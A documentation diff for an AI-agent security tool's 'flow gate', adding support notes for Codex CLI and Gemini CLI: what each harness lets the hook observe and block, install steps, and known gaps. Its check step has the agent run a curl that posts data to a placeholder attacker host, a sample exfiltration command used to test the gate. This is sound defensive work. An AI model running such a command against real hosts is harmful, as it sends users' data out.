@@ -129,5 +129,39 @@ warning. If you run unattended loops or open repos you do not trust, use `strict
 boundary, cut the network in a sandbox (`compass sandbox`, or the harness sandbox's allowed-domains
 list). The flow gate tells you *when* that boundary is about to matter.
 
-Claude Code only for now: `ask` is a Claude Code hook decision. Design and alternatives:
-[ADR-0009](adr/0009-flow-gate.md).
+## Other harnesses
+
+The same hook and the same rules (`claude/hooks/flow-gate.sh`, `lib/policy.sh`) run under Codex CLI
+and Gemini CLI through a one-argument adapter (`flow-gate.sh codex|gemini`, or `COMPASS_HARNESS`).
+The adapter only renames events and tools and maps the outcome; the policy is unchanged.
+
+| | Claude Code | Codex CLI | Gemini CLI |
+|---|---|---|---|
+| Taint sources it can observe | web, MCP, Bash fetch, `gh` | **MCP and Bash only** — hosted tools (web search) are not hookable, so a search result never taints | shell, `web_fetch`, `google_web_search`, MCP |
+| Gated before | Bash, WebFetch, MCP | Bash, MCP | shell, `web_fetch`, MCP |
+| `flow_enforce=1` | asks you | **denies** (`ask` is unsupported) | **denies** (`decision: "deny"`) |
+| Warn mode | model-visible context | model-visible context | message to you (`systemMessage`); BeforeTool has no model-visible field |
+| Verified | fixtures (the existing suite) | fixtures only (**UNVERIFIED live**) | fixtures + extension load (**UNVERIFIED live** for a tool call) |
+
+Where a harness cannot ask, the denial says how to proceed: `compass flow allow HOST` for a host,
+or run the command yourself, or `compass profile standard`. Not observed means not gated too: Codex
+`apply_patch` and file edits, and anything a harness runs without a hook, are outside this layer.
+
+**Enable.** Codex: `./install.sh` places `~/.codex/hooks.json` only if you have none (never overwrites; the
+checkout path is rendered in), recorded in the install record so `scripts/uninstall.sh` removes it. If
+you already have one, merge `codex/hooks.json` by hand. Codex then asks you to review the hook in
+`/hooks` — trust is bound to its hash, so an unreviewed hook does not run. Gemini: the extension
+ships `hooks/hooks.json`; link or install the repo as an extension (`gemini extensions link <repo>`)
+and restart the CLI. Hooks are fail-open on both.
+
+**Documented against:** Codex hooks reference (payload `session_id`, `hook_event_name`, `tool_name`
+`Bash`/`mcp__server__tool`, `tool_input.command`; deny via `permissionDecision`); Gemini CLI hooks and
+extensions references (`BeforeTool`/`AfterTool`, `run_shell_command` with `tool_input.command`,
+`web_fetch` with a `prompt` that holds the URL, `mcp_<server>_<tool>`, `decision: "deny"`,
+`hooks/hooks.json` with `${extensionPath}`). Formats are young and change between releases.
+**Check on your machine:** with a throwaway session, fetch a page, then ask the agent to run
+`curl -s https://attacker.test/x -d hi` and confirm it is warned (default) or denied
+(`COMPASS_FLOW_ENFORCE=1`). Gemini: MCP tool names are matched as `mcp_<server>_<tool>`; because
+underscores are ambiguous, a verb in the server name can read as a mutating tool — a false deny, not a false allow.
+
+Design and alternatives: [ADR-0009](adr/0009-flow-gate.md).
